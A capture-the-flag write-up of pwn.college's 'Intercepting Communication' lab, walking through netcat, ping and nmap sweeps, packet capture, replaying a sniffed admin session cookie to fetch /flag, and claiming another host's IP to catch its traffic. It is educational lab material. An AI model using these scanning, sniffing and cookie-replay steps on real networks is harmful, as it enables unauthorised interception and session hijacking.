@@ -1,0 +1,360 @@
+# Intercepting Communication
+
+> 🌐 **Web version:** [imagitech.online/writeups/pwn-college/intro-to-cybersecurity/intercepting-communication](https://imagitech.online/writeups/pwn-college/intro-to-cybersecurity/intercepting-communication)
+
+> Module 2 of 7 in [Intro to Cybersecurity](https://pwn.college/intro-to-cybersecurity/) on pwn.college, covering netcat connections, TCP shutdown semantics, local network scanning and Wireshark traffic analysis. Solved on the path to attaining the 🥋 **Orange Belt**.
+
+---
+
+## Overview
+
+Every service you interact with over a network is just bytes moving across a socket. This module drills the mechanics of that exchange using `netcat` and `nmap`, then turns the same tools on your own traffic with Wireshark.
+
+| Challenge              | What it tests                                                          |
+| ---------------------- | ---------------------------------------------------------------------- |
+| **connect**            | Establishing a TCP session with a listening service                     |
+| **send**               | Sending data over an established connection, with verbose diagnostics  |
+| **shutdown**           | Half-closing a connection cleanly and reading the trailing response   |
+| **listen**             | Binding a listener and accepting an inbound connection                |
+| **scan-1**             | Sweeping the local `/24` for live hosts with `ping`                   |
+| **scan-2**             | Sweeping a full `/16` for an open port with `nmap`                    |
+| **monitor-1**          | Capturing and inspecting packets with Wireshark                      |
+| **monitor-2**          | Capturing fragmented flags across network packets with `tcpdump` / Wireshark |
+| **sniffing-cookies**   | Sniffing session cookies from HTTP traffic and replaying to `/flag`   |
+| **network-config**     | Adding secondary IPs with `ip addr` to intercept host-specific traffic |
+
+> [!NOTE]
+> **Lab Topology**
+> The `run` script drops you into a container with two interfaces. `10.0.0.1` is
+>   you; the challenge service lives on a second host inside the same private
+>   range. `nc` connects to `10.0.0.2` on port `31337`.
+
+---
+
+## Connect
+
+The simplest possible interaction: open a TCP connection and read whatever the
+service sends back. The flag is simply the first thing the service prints.
+
+```bash
+hacker@intercepting-communication~connect:~$ cd /challenge/
+hacker@intercepting-communication~connect:/challenge$ ls
+DESCRIPTION.md  run
+hacker@intercepting-communication~connect:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# nc 10.0.0.2 31337
+pwn.college{Q049…3EzW}
+```
+
+`nc <host> <port>` opens the connection, waits for the remote side to write, and
+prints what it receives until the connection closes.
+
+---
+
+## Send
+
+Same connection, but now we write to it. Adding `-v` makes netcat report the
+connection attempt and the negotiated port.
+
+```bash
+hacker@intercepting-communication~send:~$ cd /challenge/
+hacker@intercepting-communication~send:/challenge$ ls
+DESCRIPTION.md  run
+hacker@intercepting-communication~send:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# nc 10.0.0.2 31337 -v
+root@ip-10-0-0-1:/challenge# nc 10.0.0.2 31337 -v
+Connection to 10.0.0.2 31337 port [tcp/*] succeeded!
+Hello, World!
+pwn.college{giEc…3EzW}
+```
+
+Note the transcript order: netcat prints the `succeeded!` line and the banner
+only *after* the exchange, because the output is flushed when the session
+tears down. The first invocation appears to hang, that is netcat waiting on
+the peer, not a failure.
+
+---
+
+## Shutdown
+
+`shutdown` is about the **half-close** (`shutdown()` on a socket sends FIN
+while still allowing reads in the other direction). `-q 3` tells netcat to wait
+three seconds after EOF on stdin before quitting, which gives the peer time to
+flush its response.
+
+```bash
+hacker@intercepting-communication~shutdown:~$ cd /challenge/
+hacker@intercepting-communication~shutdown:/challenge$ ls
+DESCRIPTION.md  run
+hacker@intercepting-communication~shutdown:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# nc 10.0.0.2 31337 -v -q 3
+Connection to 10.0.0.2 (10.0.0.2) 31337 port [tcp/*] succeeded!
+```
+
+Sending `Ctrl + D` closes stdin, which is the EOF the service is waiting for:
+
+```bash
+...
+pwn.college{EU_r…3EzW}
+root@ip-10-0-0-1:/challenge#
+```
+
+> [!TIP]
+> **EOF Is a Signal**
+> `Ctrl + D` is not "quit", it is an explicit end-of-file marker on stdin. A
+>   well-behaved service treats it as "I am done talking, please reply", which is
+>   why the flag only appears after the close rather than before it.
+
+---
+
+## Listen
+
+Reversing the roles, `nc -l 31337` binds to port `31337` and waits for someone
+else to connect. The flag is delivered by the connecting client.
+
+```bash
+hacker@intercepting-communication~listen:~$ cd /challenge/
+hacker@intercepting-communication~listen:/challenge$ ls
+DESCRIPTION.md  run
+hacker@intercepting-communication~listen:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# nc -l 31337
+pwn.college{QMQl…3EzW}
+root@ip-10-0-0-1:/challenge#
+```
+
+> [!WARNING]
+> **Who Is Talking?**
+> A listener answers whoever connects first. On a shared network that means an
+>   unsolicited peer can be the one that receives your flag, this is the same
+>   primitive behind ARP spoofing and rogue DHCP servers.
+
+---
+
+## Scan 1
+
+The service does not sit on a well-known address, so we sweep the local
+subnet. A single ICMP echo per host is enough to find live machines.
+
+```bash
+hacker@intercepting-communication~scan-1:~$ cd /challenge/
+hacker@intercepting-communication~scan-1:/challenge$ ls
+DESCRIPTION.md  run
+hacker@intercepting-communication~scan-1:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# for i in $(seq 1 254); do     ping -c 1 -W 1 10.0.0.$i 2>/dev/null | grep -q "1 received" && echo "10.0.0.$i is alive"; done
+-bash: child setpgid (95 to 387): Operation not permitted
+10.0.0.1 is alive
+...
+10.0.0.66 is alive
+...
+^C
+root@ip-10-0-0-1:/challenge# nc 10.0.0.66 31337
+pwn.college{canc…3EzW}
+```
+
+> [!TIP]
+> **Reading the Noise**
+> The `child setpgid ... Operation not permitted` lines are an artifact of
+>   running `ping` inside the container, not a networking error. Redirecting
+>   `stderr` to `/dev/null` (as above) keeps them out of the way.
+
+---
+
+## Scan 2
+
+A `/24` sweep only covers the immediate subnet, and the target may live
+anywhere in the wider range. `nmap` handles the full `/16` far more efficiently:
+
+```bash
+hacker@intercepting-communication~scan-2:~$ cd /challenge/
+hacker@intercepting-communication~scan-2:/challenge$ ls
+DESCRIPTION.md  run
+hacker@intercepting-communication~scan-2:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# nmap -n --min-rate 1000 -p 31337 10.0.0.0/16
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-11-16 19:48 +0000
+Nmap scan report for 10.0.0.1
+Host is up.
+
+PORT      STATE    SERVICE
+31337/tcp filtered Elite
+
+Nmap scan report for 10.0.98.162
+Host is up (0.000053s latency).
+
+PORT      STATE SERVICE
+31337/tcp open  Elite
+MAC Address: A2:83:C0:4B:95:7D (Unknown)
+
+Nmap done: 65536 IP addresses (2 hosts up) scanned in 142.30 seconds
+root@ip-10-0-0-1:/challenge# nc 10.0.98.162 31337
+pwn.college{4wDL…3EzW}
+```
+
+> [!NOTE]
+> **Reading the Nmap States**
+> **filtered** means the port did not answer, packets are being dropped
+>   somewhere on the path. **open** means the port replied, and a service is
+>   listening. The `-n` flag skips DNS resolution, which is what makes a
+>   65 000-address sweep finish in a couple of minutes instead of hours.
+
+---
+
+## Monitor
+
+The final group of challenges turns the tools around: instead of hunting for a
+service, you watch the traffic that is already flowing.
+
+### Monitor 1: Packet Capture
+
+Wireshark is started inside the challenge container and the capture begins on
+the container's interface.
+
+```bash
+hacker@intercepting-communication~monitor-1:~$ cd /challenge/
+hacker@intercepting-communication~monitor-1:/challenge$ ls
+DESCRIPTION.md  run
+hacker@intercepting-communication~monitor-1:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# wireshark
+qt.multimedia.symbolsresolver: Couldn't load pipewire-0.3 library
+qt.multimedia.symbolsresolver: Couldn't resolve pipewire-0.3 symbols
+_IceTransSocketUNIXConnect: Cannot connect to non-local host intercepting-communication~monitor-1
+ ** (wireshark:9) 18:38:28.293993 [GUI WARNING] -- Qt: Session management error: Could not open network socket
+```
+
+Clicking **Start capturing packets** brings the interface up:
+
+```bash
+...
+: Could not open network socket
+ ** (wireshark:72) 18:41:31.484373 [Capture MESSAGE] -- Capture Start ...
+ ** (wireshark:72) 18:41:31.548398 [Capture MESSAGE] -- Capture started
+ ** (wireshark:72) 18:41:31.549665 [Capture MESSAGE] -- File: "/tmp/wireshark_eth0AUQKY3.pcapng"
+```
+
+---
+
+### Monitor 2: Raw Packet Sniffing
+
+In **Monitor 2**, network packets are flowing across `eth0` containing pieces of the flag. You can launch Wireshark or use `tcpdump` directly in ASCII mode:
+
+```bash
+hacker@intercepting-communication~monitor-2:~$ cd /challenge/
+hacker@intercepting-communication~monitor-2:/challenge$ ls
+DESCRIPTION.md  run
+hacker@intercepting-communication~monitor-2:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# tcpdump -A | tee -a /tmp/wireshark.txt
+```
+
+As the packets stream in, fragments and recurring strings of the flag appear in the capture buffer:
+
+```text
+listening on eth0, link-type EN10MB (Ethernet), snapshot length 262144 bytes
+BP1.S...pwn.college{E3G_…3EzW}
+......%pwn.college{E3G_…3EzW}
+|A.....{pwn.college{E3G_…3EzW}
+[P?fk!..pwn.college{E3G_…3EzW}
+```
+
+I had ChatGPT piece together the flag for me after getting the output.
+
+---
+
+## Sniffing Cookies
+
+This challenge demonstrates intercepting plaintext web traffic to hijack sessions. An automated process makes periodic HTTP requests across the internal network.
+
+### 1. Capture the HTTP Request
+
+Launch Wireshark:
+
+```bash
+hacker@intercepting-communication~sniffing-cookies:~$ cd /challenge/
+hacker@intercepting-communication~sniffing-cookies:/challenge$ ./run
+root@ip-10-0-0-1:/challenge# wireshark
+```
+
+Click **start capturing packets** on Wireshark.
+
+Filter for HTTP, view the `GET /ping` request, and copy the **Hypertext Transfer Protocol** as ASCII Text:
+
+```http
+GET /ping HTTP/1.1
+Host: 10.0.0.2
+User-Agent: python-requests/2.32.4
+Accept-Encoding: gzip, deflate, zstd
+Accept: */*
+Connection: keep-alive
+Cookie: session=eyJ1c2VyIjoiYWRtaW4ifQ.avwM2A.7grH7Hsoj9LtVrdjFjKKhBE_8q0
+```
+
+### 2. Replay with Netcat against `/flag`
+
+Change the endpoint to `/flag` and setup netcat:
+
+```bash
+root@ip-10-0-0-1:/challenge# nc 10.0.0.2 80
+GET /flag HTTP/1.1
+Host: 10.0.0.2
+User-Agent: python-requests/2.32.4
+Accept-Encoding: gzip, deflate, zstd
+Accept: */*
+Connection: keep-alive
+Cookie: session=eyJ1c2VyIjoiYWRtaW4ifQ.avwM2A.7grH7Hsoj9LtVrdjFjKKhBE_8q0
+```
+
+The response returns the flag:
+
+```http
+HTTP/1.1 200 OK
+Server: Werkzeug/3.0.6 Python/3.8.10
+Date: Tue, 17 Nov 2026 08:34:48 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 61
+Vary: Cookie
+Connection: close
+
+pwn.college{IAR0…3EzW}
+```
+
+---
+
+## Network Configuration
+
+In this challenge, we inspect the network interface, assign an additional IP address to receive traffic intended for that destination, and catch incoming flags.
+
+```bash
+root@ip-10-0-0-1:/challenge# ip addr show eth0
+3: eth0@if4: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP group default qlen 1000
+    link/ether be:b4:99:e0:cc:e7 brd ff:ff:ff:ff:ff:ff link-netnsid 0
+    inet 10.0.0.1/24 scope global eth0
+       valid_lft forever preferred_lft forever
+
+root@ip-10-0-0-1:/challenge# ip route
+10.0.0.0/24 dev eth0 proto kernel scope link src 10.0.0.1
+
+root@ip-10-0-0-1:/challenge# ip addr add 10.0.0.3/24 dev eth0
+root@ip-10-0-0-1:/challenge# ip addr show eth0
+3: eth0@if4: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP group default qlen 1000
+    link/ether be:b4:99:e0:cc:e7 brd ff:ff:ff:ff:ff:ff link-netnsid 0
+    inet 10.0.0.1/24 scope global eth0
+       valid_lft forever preferred_lft forever
+    inet 10.0.0.3/24 scope global secondary eth0
+       valid_lft forever preferred_lft forever
+
+root@ip-10-0-0-1:/challenge# nc -lvnp 31337
+Listening on 0.0.0.0 31337
+Connection received on 10.0.0.2 48384
+pwn.college{coJv…3EzW}
+```
+
+### Breaking it down:
+
+- `ip addr`: Manage IP addresses.
+- `add`: Add an address.
+- `10.0.0.3/24`: The IP address and subnet prefix.
+- `dev eth0`: Apply it to the `eth0` interface.
+
+### The flags mean:
+
+- `-l`: Listen for incoming connections.
+- `-v`: Verbose output.
+- `-n`: Don't perform DNS lookups.
+- `-p`: Specify the listening port.
